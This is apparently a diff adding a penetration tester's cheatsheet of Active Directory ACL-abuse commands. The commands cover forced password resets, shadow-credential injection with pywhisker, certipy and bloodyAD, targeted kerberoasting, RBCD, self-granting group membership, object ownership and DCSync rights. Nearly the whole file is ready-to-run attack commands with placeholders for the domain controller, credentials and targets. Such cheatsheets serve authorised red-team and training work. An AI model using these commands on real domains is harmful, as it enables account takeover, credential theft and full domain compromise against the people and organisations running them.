@@ -1,0 +1,117 @@
+% ad, acl, dacl, shadow-credentials
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (ACLs/ACEs column).
+; Find these edges in BloodHound first (see tools/bloodhound.cheat).
+
+$ target_user: if [[ ! -z $target_user ]]; then echo $target_user; fi
+
+; ---- Enumerate rights ----
+
+# read ACEs on an object (nxc)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M daclread -o TARGET='<target_user>' ACTION=read
+
+# read ACEs on an object (impacket)
+dacledit.py -action read -target '<target_user>' -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+; ---- ForceChangePassword (reset a user's password) ----
+
+# reset via nxc (needs the right or admin)
+nxc smb <dc_ip> -u '<user>' -p '<password>' -M change-password -o USER='<target_user>' NEWPASS='<new_password>'
+
+# reset via impacket (SAMR/LDAP)
+changepasswd.py '<domain>/<target_user>@<dc_ip>' -reset -altuser '<domain>/<user>' -altpass '<password>'
+
+; ---- GenericAll / GenericWrite on a USER -> Shadow Credentials ----
+
+# add a Key Credential, get a PFX + NT hash back (nxc)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M shadow-creds -o TARGET='<target_user>' ACTION=add
+
+# add a Key Credential (certipy)
+certipy shadow auto -u '<user>@<domain>' -p '<password>' -account '<target_user>'
+
+# pywhisker: list current Key Credentials on the target
+pywhisker -d '<domain>' -u '<user>' -p '<password>' --target '<target_user>' --action list
+
+# pywhisker: add a Key Credential (prints the follow-on gettgtpkinit command)
+pywhisker -d '<domain>' -u '<user>' -p '<password>' --target '<target_user>' --action add
+
+# pywhisker: add with NT hash instead of password
+pywhisker -d '<domain>' -u '<user>' -H '<hash>' --target '<target_user>' --action add
+
+# pywhisker: add with a Kerberos ticket (KRB5CCNAME)
+pywhisker -d '<domain>' -u '<user>' -k --no-pass --target '<target_user>' --action add
+
+# pywhisker: add and save the cert as a PFX with a set password
+pywhisker -d '<domain>' -u '<user>' -p '<password>' --target '<target_user>' --action add --filename '<target_user>' --export PFX --pfx-password '<password>'
+
+# pywhisker: remove one Key Credential by device id (cleanup)
+pywhisker -d '<domain>' -u '<user>' -p '<password>' --target '<target_user>' --action remove --device-id '<device_id>'
+
+# pywhisker: clear all Key Credentials on the target (cleanup)
+pywhisker -d '<domain>' -u '<user>' -p '<password>' --target '<target_user>' --action clear
+
+; ---- GenericWrite on a USER -> targeted kerberoast ----
+
+# set a temp SPN, roast, clean up (nxc)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --targeted-kerberoast '<target_user>'
+
+# targetedKerberoast: roast every user you can write to (verbose)
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -p '<password>'
+
+# targetedKerberoast: with NT hash
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -H '<hash>'
+
+# targetedKerberoast: with a Kerberos ticket (KRB5CCNAME)
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -k --no-pass --dc-host '<dc_fqdn>'
+
+# targetedKerberoast: only one target, save to file
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -p '<password>' --request-user '<target_user>' -o kerberoast.txt
+
+; ---- GenericAll / GenericWrite on a COMPUTER -> RBCD or shadow creds ----
+
+# shadow creds on a computer (then S4U)
+certipy shadow auto -u '<user>@<domain>' -p '<password>' -account '<target>$'
+
+# pywhisker: add a Key Credential on a computer account
+pywhisker -d '<domain>' -u '<user>' -p '<password>' --target '<target>$' --action add
+
+; ---- GenericAll on a GROUP -> add member ----
+
+# add a user to a group (nxc)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M modify-group -o USER='<target_user>' GROUP='<group>'
+
+# add to a group (impacket net)
+net.py '<domain>/<user>:<password>'@<dc_ip> -k group -name '<group>' -join '<target_user>'
+
+; ---- WriteOwner / WriteDACL -> grant yourself rights ----
+
+# take ownership of an object
+owneredit.py -action write -new-owner '<user>' -target '<target_user>' -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# grant yourself a right (e.g. DCSync via FullControl) after taking ownership
+dacledit.py -action write -rights FullControl -principal '<user>' -target '<target_user>' -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+; ---- bloodyAD: one tool for most ACL write-abuse (not installed: pipx install bloodyAD) ----
+
+# general auth form (swap -p for -p ':<hash>' or -k)
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> <action>
+
+# reset a user's password (ForceChangePassword)
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> set password '<target_user>' '<new_password>'
+
+# add yourself to a group (GenericAll on group)
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> add groupMember '<group>' '<user>'
+
+# set shadow credentials on a target (GenericWrite/All) -> PFX for PKINIT
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> add shadowCredentials '<target>'
+
+# set RBCD (write msDS-AllowedToActOnBehalfOfOtherIdentity)
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> add rbcd '<target>$' '<controlled>$'
+
+# grant a principal DCSync rights
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> add dcsync '<user>'
+# add a new computer account (default MachineAccountQuota=10)
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> add computer '<name>' '<computer_password>'
+# take ownership of a target object
+bloodyAD -u '<user>' -p '<password>' -d <domain> --host <dc_ip> set owner '<target>' '<user>'
